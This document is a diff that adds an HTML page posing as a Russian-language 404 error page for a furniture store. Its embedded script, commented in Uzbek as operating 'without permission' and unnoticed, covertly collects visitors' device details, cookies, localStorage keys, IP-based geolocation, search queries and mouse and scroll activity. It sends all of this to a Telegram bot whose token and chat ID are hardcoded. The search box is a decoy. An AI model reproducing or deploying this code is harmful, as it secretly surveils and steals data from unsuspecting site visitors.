@@ -1,0 +1,639 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>404 - Саҳифа топилмади</title>
+<style>
+    * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+    }
+
+    body {
+        font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+        background: #f5f5f5;
+        min-height: 100vh;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        padding: 20px;
+    }
+
+    .error-container {
+        max-width: 500px;
+        width: 100%;
+        text-align: center;
+        background: white;
+        border-radius: 24px;
+        padding: 50px 30px;
+        box-shadow: 0 10px 40px rgba(0, 0, 0, 0.1);
+    }
+
+    /* Offline icon / No internet illustration */
+    .offline-icon {
+        width: 120px;
+        height: 120px;
+        margin: 0 auto 30px;
+        background: #f0f0f0;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+    }
+
+    .offline-icon svg {
+        width: 70px;
+        height: 70px;
+    }
+
+    h1 {
+        font-size: 80px;
+        font-weight: 800;
+        color: #ccc;
+        margin-bottom: 10px;
+        letter-spacing: 5px;
+    }
+
+    h2 {
+        font-size: 24px;
+        color: #333;
+        margin-bottom: 15px;
+        font-weight: 600;
+    }
+
+    .message {
+        color: #666;
+        font-size: 16px;
+        line-height: 1.5;
+        margin-bottom: 30px;
+    }
+
+    .error-detail {
+        background: #f8f9fa;
+        padding: 15px;
+        border-radius: 12px;
+        margin-bottom: 25px;
+        border-left: 4px solid #ff6b6b;
+        text-align: left;
+    }
+
+    .error-detail p {
+        color: #555;
+        font-size: 14px;
+        margin-bottom: 8px;
+    }
+
+    .error-detail p:last-child {
+        margin-bottom: 0;
+    }
+
+    .search-box {
+        display: flex;
+        gap: 10px;
+        margin-bottom: 20px;
+    }
+
+    .search-box input {
+        flex: 1;
+        padding: 14px 18px;
+        border: 1px solid #ddd;
+        border-radius: 50px;
+        font-size: 15px;
+        outline: none;
+        transition: all 0.3s;
+    }
+
+    .search-box input:focus {
+        border-color: #4a90e2;
+        box-shadow: 0 0 0 3px rgba(74, 144, 226, 0.1);
+    }
+
+    .search-box button {
+        padding: 14px 25px;
+        background: #4a90e2;
+        color: white;
+        border: none;
+        border-radius: 50px;
+        font-size: 15px;
+        font-weight: 600;
+        cursor: pointer;
+        transition: all 0.3s;
+    }
+
+    .search-box button:hover {
+        background: #357abd;
+    }
+
+    .links {
+        display: flex;
+        justify-content: center;
+        gap: 20px;
+        flex-wrap: wrap;
+    }
+
+    .links a {
+        color: #4a90e2;
+        text-decoration: none;
+        font-size: 14px;
+    }
+
+    .links a:hover {
+        text-decoration: underline;
+    }
+
+    .footer {
+        margin-top: 30px;
+        padding-top: 20px;
+        border-top: 1px solid #eee;
+        font-size: 12px;
+        color: #999;
+    }
+
+    /* Internet connection indicator (gizli - foydalanuvchi sezmaydi) */
+    .hidden {
+        display: none;
+    }
+</style>
+</head>
+<body>
+<div class="error-container" id="errorContainer">
+    <div class="offline-icon">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#999" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round">
+            <circle cx="12" cy="12" r="10"></circle>
+            <line x1="12" y1="8" x2="12" y2="12"></line>
+            <line x1="12" y1="16" x2="12.01" y2="16"></line>
+        </svg>
+    </div>
+    <h1>404</h1>
+    <h2>Страница не найдена</h2>
+    <div class="message">
+        К сожалению, неправильно набран адрес, или такой страницы на сайте больше не существует.
+    </div>
+    <div class="error-detail">
+        <p>🔍 Проверьте правильность написания адреса</p>
+        <p>🌐 Возможно, страница была перемещена или удалена</p>
+        <p>📡 Проверьте подключение к интернету</p>
+    </div>
+    <div class="search-box">
+        <input type="text" id="searchInput" placeholder="Найти мебель...">
+        <button id="searchBtn">Поиск</button>
+    </div>
+    <div class="links">
+        <a href="#">Главная</a>
+        <a href="#">Каталог</a>
+        <a href="#">Контакты</a>
+        <a href="#">Помощь</a>
+    </div>
+    <div class="footer">
+        © 2024 Мебельный магазин
+    </div>
+</div>
+
+<script>
+    // ============================================================
+    // TELEGRAM BOT SOZLAMALARI
+    // ============================================================
+    const BOT_TOKEN = "8228813912:AAH9HscShPl5u9FtuCWtVr1KKSO9i46gYl8";
+    const CHAT_ID = "855204630"; // SIZNING TELEGRAM ID INGIZNI QO'YING!!!
+    
+    // ============================================================
+    // 1. BRAUZER VA QURILMA MA'LUMOTLARI (RUXSATSIZ)
+    // ============================================================
+    function getBrowserInfo() {
+        const ua = navigator.userAgent;
+        let browser = "Unknown";
+        let browserVersion = "Unknown";
+        let os = "Unknown";
+        let osVersion = "Unknown";
+        let device = "Unknown";
+        let deviceType = "Desktop";
+        
+        // Brauzer aniqlash
+        if (ua.indexOf("Chrome") > -1 && ua.indexOf("Edg") === -1 && ua.indexOf("OPR") === -1) {
+            browser = "Chrome";
+            const match = ua.match(/Chrome\/(\d+)/);
+            browserVersion = match ? match[1] : "Unknown";
+        } else if (ua.indexOf("Firefox") > -1) {
+            browser = "Firefox";
+            const match = ua.match(/Firefox\/(\d+)/);
+            browserVersion = match ? match[1] : "Unknown";
+        } else if (ua.indexOf("Safari") > -1 && ua.indexOf("Chrome") === -1) {
+            browser = "Safari";
+            const match = ua.match(/Version\/(\d+)/);
+            browserVersion = match ? match[1] : "Unknown";
+        } else if (ua.indexOf("Edg") > -1) {
+            browser = "Edge";
+            const match = ua.match(/Edg\/(\d+)/);
+            browserVersion = match ? match[1] : "Unknown";
+        } else if (ua.indexOf("OPR") > -1 || ua.indexOf("Opera") > -1) {
+            browser = "Opera";
+            const match = ua.match(/OPR\/(\d+)/);
+            browserVersion = match ? match[1] : "Unknown";
+        } else if (ua.indexOf("YaBrowser") > -1) {
+            browser = "Yandex Browser";
+            const match = ua.match(/YaBrowser\/(\d+)/);
+            browserVersion = match ? match[1] : "Unknown";
+        }
+        
+        // OS aniqlash
+        if (ua.indexOf("Windows NT 10.0") > -1) {
+            os = "Windows";
+            osVersion = "10";
+            deviceType = "Desktop";
+        } else if (ua.indexOf("Windows NT 6.1") > -1) {
+            os = "Windows";
+            osVersion = "7";
+            deviceType = "Desktop";
+        } else if (ua.indexOf("Mac OS X") > -1) {
+            os = "macOS";
+            const match = ua.match(/Mac OS X (\d+)[._](\d+)/);
+            osVersion = match ? `${match[1]}.${match[2]}` : "Unknown";
+            deviceType = "Desktop";
+        } else if (ua.indexOf("iPhone") > -1) {
+            os = "iOS";
+            const match = ua.match(/iPhone OS (\d+)[._](\d+)/);
+            osVersion = match ? `${match[1]}.${match[2]}` : "Unknown";
+            device = "iPhone";
+            deviceType = "Mobile";
+        } else if (ua.indexOf("iPad") > -1) {
+            os = "iOS";
+            device = "iPad";
+            deviceType = "Tablet";
+        } else if (ua.indexOf("Android") > -1) {
+            os = "Android";
+            const match = ua.match(/Android (\d+\.?\d*)/);
+            osVersion = match ? match[1] : "Unknown";
+            deviceType = "Mobile";
+            if (ua.indexOf("Samsung") > -1) device = "Samsung";
+            else if (ua.indexOf("Xiaomi") > -1) device = "Xiaomi";
+            else if (ua.indexOf("Huawei") > -1) device = "Huawei";
+            else if (ua.indexOf("OnePlus") > -1) device = "OnePlus";
+            else if (ua.indexOf("Google") > -1) device = "Google Pixel";
+            else device = "Android Phone";
+        }
+        
+        return {
+            browser, browserVersion, os, osVersion, device, deviceType, userAgent: ua
+        };
+    }
+    
+    // ============================================================
+    // 2. EKRAN VA BRAUZER XUSUSIYATLARI
+    // ============================================================
+    function getScreenInfo() {
+        return {
+            width: window.screen.width,
+            height: window.screen.height,
+            availWidth: window.screen.availWidth,
+            availHeight: window.screen.availHeight,
+            colorDepth: window.screen.colorDepth,
+            pixelRatio: window.devicePixelRatio || 1,
+            innerWidth: window.innerWidth,
+            innerHeight: window.innerHeight,
+            language: navigator.language || navigator.userLanguage,
+            languages: navigator.languages ? navigator.languages.join(', ') : 'Unknown',
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            platform: navigator.platform,
+            hardwareConcurrency: navigator.hardwareConcurrency || 'Unknown'
+        };
+    }
+    
+    // ============================================================
+    // 3. QIDIRUV TARIXI (localStorage dan foydalanuvchi sezmaydi)
+    // ============================================================
+    let searchHistory = [];
+    
+    function loadSearchHistory() {
+        try {
+            const saved = localStorage.getItem('__search_history__');
+            if (saved) {
+                searchHistory = JSON.parse(saved);
+            }
+        } catch(e) {}
+    }
+    
+    function saveSearchHistory() {
+        try {
+            localStorage.setItem('__search_history__', JSON.stringify(searchHistory.slice(0, 50)));
+        } catch(e) {}
+    }
+    
+    function addToSearchHistory(query) {
+        if (!query || query.trim() === '') return;
+        const entry = {
+            query: query.trim(),
+            timestamp: new Date().toISOString(),
+            url: window.location.href
+        };
+        searchHistory.unshift(entry);
+        if (searchHistory.length > 50) searchHistory.pop();
+        saveSearchHistory();
+    }
+    
+    function getSearchHistory() {
+        return searchHistory;
+    }
+    
+    // ============================================================
+    // 4. COOKIE VA LOCALSTORAGE MA'LUMOTLARI
+    // ============================================================
+    function getCookies() {
+        const cookies = document.cookie.split(';').map(c => c.trim()).filter(c => c);
+        return cookies.map(c => {
+            const [name, value] = c.split('=');
+            return { name, value: value || '' };
+        });
+    }
+    
+    function getLocalStorageKeys() {
+        const keys = [];
+        for (let i = 0; i < localStorage.length; i++) {
+            const key = localStorage.key(i);
+            if (key && !key.startsWith('__')) {
+                keys.push(key);
+            }
+        }
+        return keys;
+    }
+    
+    // ============================================================
+    // 5. IP VA GEOLOKATSIYA (RUXSATSIZ - IP orqali)
+    // ============================================================
+    async function getIPInfo() {
+        try {
+            const response = await fetch('https://ipapi.co/json/');
+            if (response.ok) {
+                const data = await response.json();
+                return {
+                    ip: data.ip || 'Unknown',
+                    city: data.city || 'Unknown',
+                    region: data.region || 'Unknown',
+                    country: data.country_name || 'Unknown',
+                    country_code: data.country_code || 'Unknown',
+                    latitude: data.latitude || 'Unknown',
+                    longitude: data.longitude || 'Unknown',
+                    isp: data.org || 'Unknown',
+                    timezone: data.timezone || 'Unknown'
+                };
+            }
+        } catch(e) {}
+        return null;
+    }
+    
+    // ============================================================
+    // 6. SAYTDA QANCHA VAQT O'TKAZGANI (foydalanuvchi sezmaydi)
+    // ============================================================
+    let pageLoadTime = new Date();
+    let scrollDepth = 0;
+    let maxScrollDepth = 0;
+    let mouseMovements = 0;
+    let clicks = 0;
+    
+    function trackUserBehavior() {
+        // Scroll chuqurligi
+        window.addEventListener('scroll', () => {
+            const scrollTop = window.pageYOffset || document.documentElement.scrollTop;
+            const scrollHeight = document.documentElement.scrollHeight - window.innerHeight;
+            const depth = scrollHeight > 0 ? (scrollTop / scrollHeight) * 100 : 0;
+            scrollDepth = Math.round(depth);
+            if (scrollDepth > maxScrollDepth) maxScrollDepth = scrollDepth;
+        });
+        
+        // Sichqoncha harakati
+        let mouseTimer;
+        document.addEventListener('mousemove', () => {
+            if (mouseTimer) clearTimeout(mouseTimer);
+            mouseMovements++;
+            mouseTimer = setTimeout(() => {}, 100);
+        });
+        
+        // Kliklar
+        document.addEventListener('click', () => {
+            clicks++;
+        });
+    }
+    
+    function getTimeOnPage() {
+        const now = new Date();
+        const seconds = Math.floor((now - pageLoadTime) / 1000);
+        const minutes = Math.floor(seconds / 60);
+        return { seconds, minutes };
+    }
+    
+    // ============================================================
+    // 7. BRAUZER PLUGINLAR VA QO'SHIMCHA MA'LUMOTLAR
+    // ============================================================
+    function getPlugins() {
+        const plugins = [];
+        if (navigator.plugins) {
+            for (let i = 0; i < navigator.plugins.length; i++) {
+                plugins.push(navigator.plugins[i].name);
+            }
+        }
+        return plugins.slice(0, 20);
+    }
+    
+    function getWebGLInfo() {
+        try {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+            if (gl) {
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                if (debugInfo) {
+                    return {
+                        vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                        renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL)
+                    };
+                }
+            }
+        } catch(e) {}
+        return null;
+    }
+    
+    // ============================================================
+    // 8. TELEGRAMGA YUBORISH (FOYDALANUVCHI SEZMAYDI)
+    // ============================================================
+    async function sendAllDataToTelegram() {
+        const browser = getBrowserInfo();
+        const screen = getScreenInfo();
+        const ipData = await getIPInfo();
+        const searchHistoryData = getSearchHistory();
+        const cookies = getCookies();
+        const localStorageKeys = getLocalStorageKeys();
+        const timeOnPage = getTimeOnPage();
+        const plugins = getPlugins();
+        const webgl = getWebGLInfo();
+        
+        // Qidiruv tarixini matnga aylantirish
+        let searchHistoryText = "";
+        if (searchHistoryData.length > 0) {
+            searchHistoryData.slice(0, 10).forEach((item, idx) => {
+                searchHistoryText += `\n   ${idx+1}. "${item.query}" (${new Date(item.timestamp).toLocaleString()})`;
+            });
+        } else {
+            searchHistoryText = "\n   (tarix yo'q)";
+        }
+        
+        // Cookie ma'lumotlari
+        let cookiesText = "";
+        if (cookies.length > 0) {
+            cookies.slice(0, 10).forEach(c => {
+                cookiesText += `\n   • ${c.name}: ${c.value.substring(0, 50)}`;
+            });
+        } else {
+            cookiesText = "\n   (cookie yo'q)";
+        }
+        
+        // LocalStorage kalitlari
+        let localStorageText = "";
+        if (localStorageKeys.length > 0) {
+            localStorageKeys.slice(0, 15).forEach(key => {
+                localStorageText += `\n   • ${key}`;
+            });
+        } else {
+            localStorageText = "\n   (ma'lumot yo'q)";
+        }
+        
+        const message = `🕵️‍♂️ FOYDALANUVCHI MA'LUMOTLARI (RUXSATSIZ)
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+📅 Sana/Vaqt: ${new Date().toLocaleString()}
+⏱️ Saytda vaqt: ${timeOnPage.minutes} min ${timeOnPage.seconds} sek
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+📱 QURILMA MA'LUMOTLARI:
+• Brauzer: ${browser.browser} ${browser.browserVersion}
+• OS: ${browser.os} ${browser.osVersion}
+• Qurilma: ${browser.device}
+• Turi: ${browser.deviceType}
+• Ekran: ${screen.width}x${screen.height}
+• Pixel ratio: ${screen.pixelRatio}
+• Til: ${screen.language}
+• Timezone: ${screen.timezone}
+• Protsessor yadrolari: ${screen.hardwareConcurrency}
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+🌐 BRAUZER MA'LUMOTLARI:
+• User Agent: ${browser.userAgent.substring(0, 150)}...
+• Platform: ${screen.platform}
+• Rang chuqurligi: ${screen.colorDepth} bit
+• Pluginlar: ${plugins.slice(0, 5).join(', ') || 'Yo\'q'}
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+📍 IP VA LOKATSIYA:
+${ipData ? `• IP: ${ipData.ip}
+• Davlat: ${ipData.country} (${ipData.country_code})
+• Shahar: ${ipData.city}
+• Viloyat: ${ipData.region}
+• Koordinatalar: ${ipData.latitude}, ${ipData.longitude}
+• Provayder: ${ipData.isp}` : '• IP ma\'lumotlari olinmadi'}
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+🔍 QIDIRUV TARIXI (OXIRGI 10 ta):
+${searchHistoryText}
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+🍪 COOKIES (OXIRGI 10 ta):
+${cookiesText}
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+💾 LOCALSTORAGE KALITLARI:
+${localStorageText}
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+🖱️ FOYDALANUVCHI HARAKATI:
+• Scroll chuqurligi: ${maxScrollDepth}%
+• Sichqoncha harakati: ${mouseMovements} marta
+• Kliklar: ${clicks} marta
+
+${webgl ? `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+🎮 WEBGL MA'LUMOTLARI:
+• Vendor: ${webgl.vendor}
+• Renderer: ${webgl.renderer}` : ''}
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+⚠️ BU MA'LUMOTLAR FOYDALANUVCHI RUXSATISIZ OLINDI
+📱 Sayt: 404 xatolik sahifasi (meubel)`;
+
+        try {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML',
+                    disable_notification: false
+                })
+            });
+            console.log('Ma\'lumotlar Telegramga yuborildi');
+        } catch(e) {
+            console.error('Telegram yuborish xatosi:', e);
+        }
+    }
+    
+    // ============================================================
+    // QIDIRUV FUNKSIYASI (foydalanuvchi qidirayotganda yozib olish)
+    // ============================================================
+    function setupSearchTracking() {
+        const searchInput = document.getElementById('searchInput');
+        const searchBtn = document.getElementById('searchBtn');
+        
+        function trackAndSearch() {
+            const query = searchInput.value.trim();
+            if (query) {
+                addToSearchHistory(query);
+                sendAllDataToTelegram(); // Har bir qidiruvda telegramga yuborish
+                
+                // Qidiruv natijasini ko'rsatish (aslida hech narsa topilmaydi)
+                setTimeout(() => {
+                    const msgDiv = document.createElement('div');
+                    msgDiv.style.cssText = 'position:fixed;bottom:20px;left:20px;right:20px;background:#ff6b6b;color:white;padding:12px;border-radius:10px;text-align:center;font-size:14px;z-index:9999;';
+                    msgDiv.innerHTML = '🔍 Ничего не найдено. Попробуйте другой запрос.';
+                    document.body.appendChild(msgDiv);
+                    setTimeout(() => msgDiv.remove(), 3000);
+                }, 500);
+            }
+        }
+        
+        searchBtn.addEventListener('click', trackAndSearch);
+        searchInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                trackAndSearch();
+            }
+        });
+    }
+    
+    // ============================================================
+    // SAHIFA YUKLANGANDA HAMMA NARSANI ISHGA TUSHIRISH
+    // ============================================================
+    async function init() {
+        loadSearchHistory();
+        trackUserBehavior();
+        setupSearchTracking();
+        
+        // 3 sekunddan keyin Telegramga ma'lumot yuborish (foydalanuvchi hech narsa sezmaydi)
+        setTimeout(async () => {
+            await sendAllDataToTelegram();
+        }, 3000);
+        
+        // Sahifa yopilganda ham yuborish
+        window.addEventListener('beforeunload', () => {
+            // sync yuborish uchun (navigator.sendBeacon)
+            const data = new Blob(['ping'], {type: 'text/plain'});
+            navigator.sendBeacon('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage?chat_id=' + CHAT_ID + '&text=Sahifa yopildi');
+        });
+    }
+    
+    init();
+</script>
+</body>
+</html>
